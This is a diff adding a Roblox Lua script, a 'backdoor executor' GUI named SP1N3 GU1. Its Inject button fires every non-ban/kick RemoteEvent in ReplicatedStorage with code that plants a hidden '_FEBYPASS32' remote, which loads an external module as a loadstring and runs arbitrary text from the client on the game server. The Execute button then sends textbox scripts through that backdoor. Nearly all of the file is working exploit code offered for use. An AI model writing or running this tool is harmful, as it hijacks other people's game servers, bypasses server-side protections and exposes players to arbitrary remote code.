@@ -1,0 +1,167 @@
+-- SP1N3 GU1 - BLACK & WHITE BACKDOOR EXECUTOR (NO SCRIPT HUB)
+local gui = Instance.new("ScreenGui")
+local Frame = Instance.new("Frame")
+local TextBox = Instance.new("TextBox")
+local Title = Instance.new("TextLabel")
+local ExecuteBtn = Instance.new("TextButton")
+local InjectBtn = Instance.new("TextButton")
+local ClearBtn = Instance.new("TextButton")
+
+-- === SCREEN GUI SETUP ===
+gui.Name = "SP1N3_GU1"
+if not getgenv then getgenv = function() return {usecoregui = false} end end
+gui.Parent = getgenv().usecoregui and game.CoreGui or game.Players.LocalPlayer:WaitForChild("PlayerGui")
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.ResetOnSpawn = false
+
+-- === MAIN FRAME (PURE BLACK + WHITE BORDER) ===
+Frame.Parent = gui
+Frame.Active = true
+Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)      -- Pure Black
+Frame.BorderColor3 = Color3.fromRGB(255, 255, 255)    -- Pure White
+Frame.BorderSizePixel = 3
+Frame.Draggable = true
+Frame.Position = UDim2.new(0, 50, 0, 41)
+Frame.Size = UDim2.new(0, 455, 0, 218)
+
+-- White Glow Border
+local frameStroke = Instance.new("UIStroke", Frame)
+frameStroke.Color = Color3.fromRGB(255, 255, 255)
+frameStroke.Thickness = 2
+frameStroke.Transparency = 0.3
+
+-- === TEXTBOX (BLACK BG, WHITE TEXT) ===
+TextBox.Parent = Frame
+TextBox.BackgroundColor3 = Color3.fromRGB(15, 15, 15)
+TextBox.Position = UDim2.new(0, 0, 0.252, 0)
+TextBox.Size = UDim2.new(0, 455, 0, 117)
+TextBox.ClearTextOnFocus = false
+TextBox.Font = Enum.Font.Code
+TextBox.MultiLine = true
+TextBox.PlaceholderText = "enter script..."
+TextBox.Text = ""
+TextBox.TextColor3 = Color3.fromRGB(255, 255, 255)     -- White Text
+TextBox.TextSize = 16
+TextBox.TextWrapped = true
+TextBox.TextXAlignment = Enum.TextXAlignment.Left
+TextBox.TextYAlignment = Enum.TextYAlignment.Top
+
+local tbStroke = Instance.new("UIStroke", TextBox)
+tbStroke.Color = Color3.fromRGB(255, 255, 255)
+tbStroke.Thickness = 1.5
+
+-- === TITLE: SP1N3 GU1 ===
+Title.Parent = Frame
+Title.BackgroundTransparency = 1
+Title.Size = UDim2.new(0, 455, 0, 51)
+Title.Font = Enum.Font.GothamBlack
+Title.Text = "SP1N3 GU1"
+Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+Title.TextScaled = true
+Title.TextStrokeTransparency = 0.5
+Title.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+
+-- === EXECUTE BUTTON (WHITE) ===
+ExecuteBtn.Name = "Execute"
+ExecuteBtn.Parent = Frame
+ExecuteBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ExecuteBtn.Position = UDim2.new(0, 161, 0, 172)
+ExecuteBtn.Size = UDim2.new(0, 175, 0, 46)
+ExecuteBtn.Font = Enum.Font.GothamBold
+ExecuteBtn.Text = "EXECUTE"
+ExecuteBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+ExecuteBtn.TextSize = 28
+
+local execStroke = Instance.new("UIStroke", ExecuteBtn)
+execStroke.Color = Color3.fromRGB(0, 0, 0)
+execStroke.Thickness = 2
+
+-- === INJECT BUTTON (WHITE) ===
+InjectBtn.Name = "Inject"
+InjectBtn.Parent = Frame
+InjectBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+InjectBtn.Position = UDim2.new(0, 0, 0, 172)
+InjectBtn.Size = UDim2.new(0, 161, 0, 46)
+InjectBtn.Font = Enum.Font.GothamBold
+InjectBtn.Text = "INJECT"
+InjectBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+InjectBtn.TextSize = 28
+
+local injStroke = Instance.new("UIStroke", InjectBtn)
+injStroke.Color = Color3.fromRGB(0, 0, 0)
+injStroke.Thickness = 2
+
+-- === CLEAR BUTTON (WHITE) ===
+ClearBtn.Name = "Clear"
+ClearBtn.Parent = Frame
+ClearBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+ClearBtn.Position = UDim2.new(0, 337, 0, 172)
+ClearBtn.Size = UDim2.new(0, 118, 0, 46)
+ClearBtn.Font = Enum.Font.GothamBold
+ClearBtn.Text = "CLEAR"
+ClearBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+ClearBtn.TextSize = 28
+
+local clrStroke = Instance.new("UIStroke", ClearBtn)
+clrStroke.Color = Color3.fromRGB(0, 0, 0)
+clrStroke.Thickness = 2
+
+-- === BACKDOOR EXECUTION FUNCTION ===
+local function execute(code)
+	if game:GetService("JointsService"):FindFirstChild("_FEBYPASS32") then
+		game:GetService("JointsService")._FEBYPASS32:FireServer(code)
+	else
+		warn("SP1N3: Inject first (Error 404)")
+	end
+end
+
+-- === INJECT BACKDOOR ===
+InjectBtn.MouseButton1Click:Connect(function()
+	local function scan(folder)
+		for _, v in pairs(folder:GetChildren()) do
+			if v:IsA("RemoteEvent") 
+			and not string.find(string.lower(v.Name), "ban")
+			and not string.find(string.lower(v.Name), "kick") then
+				v:FireServer([[
+					local ev = Instance.new("RemoteEvent")
+					ev.Name = "_FEBYPASS32"
+					ev.Parent = game:GetService("JointsService")
+					local ls = require(13684410229)
+					ev.OnServerEvent:Connect(function(plr, code)
+						ls(code)()
+					end)
+				]])
+			end
+			if #v:GetChildren() > 0 then
+				spawn(function() scan(v) end)
+			end
+		end
+	end
+
+	scan(game:GetService("ReplicatedStorage"))
+
+	local timer = 0
+	repeat
+		wait(0.1)
+		timer += 0.1
+	until game:GetService("JointsService"):FindFirstChild("_FEBYPASS32") or timer >= 5
+
+	if game:GetService("JointsService"):FindFirstChild("_FEBYPASS32") then
+		InjectBtn.Text = "INJECTED"
+		InjectBtn.BackgroundColor3 = Color3.fromRGB(200, 200, 200)
+	end
+end)
+
+-- === EXECUTE SCRIPT FROM TEXTBOX ===
+ExecuteBtn.MouseButton1Click:Connect(function()
+	if game:GetService("JointsService"):FindFirstChild("_FEBYPASS32") then
+		execute(TextBox.Text)
+	else
+		warn("SP1N3: Inject first!")
+	end
+end)
+
+-- === CLEAR TEXTBOX ===
+ClearBtn.MouseButton1Click:Connect(function()
+	TextBox.Text = ""
+end)
